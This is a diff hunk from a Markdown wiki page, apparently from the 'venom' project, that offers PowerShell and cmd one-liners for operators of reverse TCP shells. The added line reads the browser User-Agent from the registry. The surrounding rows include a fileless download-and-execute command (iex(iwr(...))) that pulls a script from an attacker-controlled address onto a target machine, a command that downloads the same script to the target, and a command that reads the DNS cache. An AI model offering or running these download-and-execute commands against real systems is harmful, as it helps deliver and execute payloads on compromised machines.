@@ -45,6 +45,7 @@
 |cmd /c ipconfig /displaydns \| findstr /C:"Record Name" /C:"A (Host) Record"|List Remote-Host DNS Entrys|
 |iex(iwr("http://192.168.1.72/webserver.ps1"))|download cmdlet to target machine and exec (FileLess)|
 |iwr -Uri http://192.168.1.72/webserver.ps1 -OutFile $env:tmp\webserver.ps1|download cmdlet to target machine|
+|Get-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\internet settings" -Name 'User Agent' -ErrorAction SilentlyContinue\|Select-Object 'User Agent'|Get User Agent|
 
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
 <br /><br />
